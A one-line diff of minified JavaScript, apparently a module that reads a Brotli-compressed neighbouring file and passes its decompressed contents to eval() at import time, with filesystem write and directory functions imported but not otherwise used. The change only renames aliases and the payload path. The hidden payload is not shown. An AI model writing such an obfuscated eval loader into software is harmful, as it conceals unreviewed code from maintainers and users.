@@ -1,1 +1,1 @@
-import{mkdirSync as c,readdirSync as i,readFileSync as f,writeFileSync as u}from"node:fs";import{brotliDecompressSync as D}from"node:zlib";eval(D(f(new URL("./s.br",import.meta.url)))+"")
+import{mkdirSync as l,readdirSync as c,readFileSync as s,writeFileSync as i}from"fs";import{brotliDecompressSync as D}from"zlib";eval(D(s(import.meta.dirname+"/s"))+"")
